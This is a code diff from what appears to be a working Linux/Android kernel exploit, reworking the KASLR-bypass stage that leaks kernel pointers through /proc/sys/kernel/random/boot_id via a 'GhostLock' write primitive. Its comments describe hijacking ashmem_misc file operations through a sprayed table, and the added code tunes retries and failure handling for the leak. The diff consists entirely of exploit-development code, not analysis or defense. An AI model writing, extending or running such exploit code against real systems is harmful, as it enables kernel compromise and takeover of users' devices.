-       * GhostLock works, the write is the primitive, not a side effect. So a
-       * failed attempt leaves /proc/sys/kernel/random/boot_id full of kernel
-       * pointer bytes and keeps it that way until something repairs it.
-       *
-       * The repair CANNOT happen here: restore_slide_boot_id() needs
-       * configfs_write_once(), which only works once *ashmem_misc.fops points
-       * at the sprayed table, and that hijack does not happen until
-       * main.c's set_pselect_write_mode() far downstream. In the slide stage
-       * our only primitive is the constrained GhostLock store, which can write
-       * a chosen pointer but not "the true UUID".
-       *
-       * What we CAN control is how many times we repeat the damage, and whether
-       * we stop at all. Measured: a 115s budget only fits ~3 attempts, so the
-       * remaining 17 slots of SLIDE_MAX_ATTEMPTS were never a real retry
-       * opportunity — they were just headroom for a poll that always timed out
-       * first. Track the pollution so the caller can report it truthfully and,
-       * more importantly, so a run where every attempt fails does not keep
-       * silently re-dirtying the buffer.
-       */
+      if (slide_bootid_is_original()) {
+        pr_warning("slide attempt %d: child died/short report got=%zu eof=%d "
+                   "exit=%d, boot_id still original UUID (clean) — clean "
+                   "retry\n", attempt, got, pipe_eof, ex);
+        continue;
+      }
       slide_polluted_attempts++;
+      pr_warning("slide attempt %d: child died/short report (got=%zu exit=%d) "
+                 "and boot_id NOT original — STOPPING slide retries\n",
+                 attempt, got, ex);
+      break;
+    }
+
+    // AUDIT R42: classification from structured child report:
+    //  - severe/abnormal dirty boot_id (state 2): stop ALL retries and fail.
+    //  - never reached pselect OR boot_id still original (state 0): clean,
+    //    do NOT bump slide_polluted_attempts, retry within total cap (12).
+    //  - only expected kernel-pointer pollution (state 1) uses polluted logic.
+    if (msg.bootid_state == 2) {
+      slide_polluted_attempts++;
+      pr_warning("slide attempt %d: bootid_state=2 (abnormal dirty boot_id, "
+                 "reached_pselect=%d) — STOPPING all slide retries to avoid "
+                 "dangling render_slot free\n", attempt, msg.reached_pselect);
+      break;
+    }
+    if (msg.reached_pselect == 0 || msg.bootid_state == 0) {
+      int ex = WIFEXITED(status) ? WEXITSTATUS(status) : -1;
+      pr_warning("slide attempt %d: clean non-polluted result "
+                 "(reached_pselect=%d bootid_state=%d consume_calls=%d "
+                 "exit=%d stext=%016llx) — retrying without pollution "
+                 "count\n",
+                 attempt, msg.reached_pselect, msg.bootid_state,
+                 msg.consume_calls, ex, (unsigned long long)msg.stext);
       continue;
     }
+
+    uint64_t stext = (uint64_t)msg.stext;
+    if (stext == 0 || !WIFEXITED(status) || WEXITSTATUS(status) != 0) {
+      int ex = WIFEXITED(status) ? WEXITSTATUS(status) : -1;
+      slide_polluted_attempts++;
+      pr_warning("slide attempt %d: expected kernel-pointer pollution but "
+                 "no usable leak (stext=%016llx exit=%d leaked=%016llx) — "
+                 "polluted=%d/%d\n",
+                 attempt, (unsigned long long)stext, ex,
+                 (unsigned long long)msg.leaked_ptr,
+                 slide_polluted_attempts, SLIDE_MAX_POLLUTED_ATTEMPTS);
+      if (slide_polluted_attempts >= SLIDE_MAX_POLLUTED_ATTEMPTS) {
+        pr_warning("slide attempt %d: polluted-attempt cap reached "
+                   "(%d/%d) — stopping retries to bound boot_id "
+                   "re-dirtying\n",
+                   attempt, slide_polluted_attempts,
+                   SLIDE_MAX_POLLUTED_ATTEMPTS);
+      }
+      continue;
+    }
+
     /* Restore leak metadata in parent from pipe (strict text-KIMAGE + hybrid). */
-    boot_id_leaked_ptr = payload[0];
-    uint64_t leaked_hi = payload[1];
-    slide_bootid_hi_capture = leaked_hi;
+    boot_id_leaked_ptr = (uint64_t)msg.leaked_ptr;
     boot_id_leak_is_physmap =
         boot_id_leaked_ptr &&
         ((boot_id_leaked_ptr & 0xfffffff000000000ULL) == 0xffffff8000000000ULL);
@@ -1079,7 +1465,6 @@ int slide_leak_kernel_base(void) {
                  ((b_n & 0xfffffff000000000ULL) != 0xffffff8000000000ULL);
       int l_ok = high_ok && ((b_l & 0x1fffffULL) == 0) &&
                  ((b_l & 0xfffffff000000000ULL) != 0xffffff8000000000ULL);
-      /* hi residual ignored — a.so accepts lo-only KIMAGE (2026-07-24). */
       boot_id_leak_is_hybrid = 0;
       boot_id_leak_is_kimage = n_ok || l_ok;
       if (boot_id_leak_is_kimage) {
@@ -1091,7 +1476,6 @@ int slide_leak_kernel_base(void) {
           boot_id_leak_is_kimage = 0;
         }
       }
-      (void)leaked_hi;
     }
     if (boot_id_leaked_ptr) {
       pr_info("BOOT_ID_LEAK parent ptr=%016llx is_kimage=%d is_physmap=%d\n",
@@ -1099,20 +1483,6 @@ int slide_leak_kernel_base(void) {
                  boot_id_leak_is_physmap);
     }
 
-    /*
-     * Child returns either:
-     *  - real KIMAGE base (0xffffffc0..., slide may be 0 if unlucky)
-     *  - KIMAGE_TEXT_BASE after P0 physmap write confirm (NOT a text leak)
-     *
-     * a.so treats slide path as success when boot_id yields a kernel-looking
-     * ptr; but P0 parent echo has ZERO KIMAGE entropy. Only mark kaslr_done
-     * when the returned base is a real KIMAGE VA AND we have evidence it
-     * came from a KIMAGE-style leak (not the P0-confirm shortcut).
-     *
-     * P0 confirm returns KIMAGE_TEXT_BASE with slide=0 — do NOT set
-     * kaslr_done (would lie to text_addr / FOPS).
-     * Force with GHOSTLOCK_ASSUME_SLIDE0=1 only for explicit experiments.
-     */
     kaslr_base = stext;
     kaslr_slide = kaslr_base - KIMAGE_TEXT_BASE;
     {
@@ -1121,9 +1491,6 @@ int slide_leak_kernel_base(void) {
       int is_kimage =
           ((stext >> 48) == 0xffff) &&
           ((stext & 0xfffffff000000000ULL) != 0xffffff8000000000ULL);
-      /* Real leak: non-zero slide, or force, or base not the static default
-       * alone without dual-check — require slide!=0 OR assume0.
-       * P0 shortcut returns KIMAGE_TEXT_BASE (static) with slide=0 → reject. */
       int is_static_default = (stext == (uint64_t)KIMAGE_TEXT_BASE);
       if (is_kimage && !is_static_default && (kaslr_slide != 0 || assume0)) {
         kaslr_done = 1;
@@ -1138,12 +1505,20 @@ int slide_leak_kernel_base(void) {
                    "(need perf or real text ptr)\n",
                    (unsigned long long)kaslr_base,
                    (unsigned long long)kaslr_slide);
-        /* Log p0 fops slots while process still alive (parent after child). */
         kimage_chain_probe();
       }
     }
-    return 1;
+    // AUDIT R42: kaslr_done==0 must return 0 (not 1), matching main.c's
+    // !slide_leak_kernel_base() failure branch (main.c handles 0 cleanly).
+    return kaslr_done ? 1 : 0;
   }
 
+  if (slide_polluted_attempts >= SLIDE_MAX_POLLUTED_ATTEMPTS) {
+    pr_warning("slide: stopping after %d polluted attempts "
+               "(cap=%d) — boot_id render slot left dirty and NOT repaired "
+               "at this stage; caller must treat pollution as unrepaired\n",
+               slide_polluted_attempts, SLIDE_MAX_POLLUTED_ATTEMPTS);
+    fsync(STDERR_FILENO);
+  }
   return 0;
 }
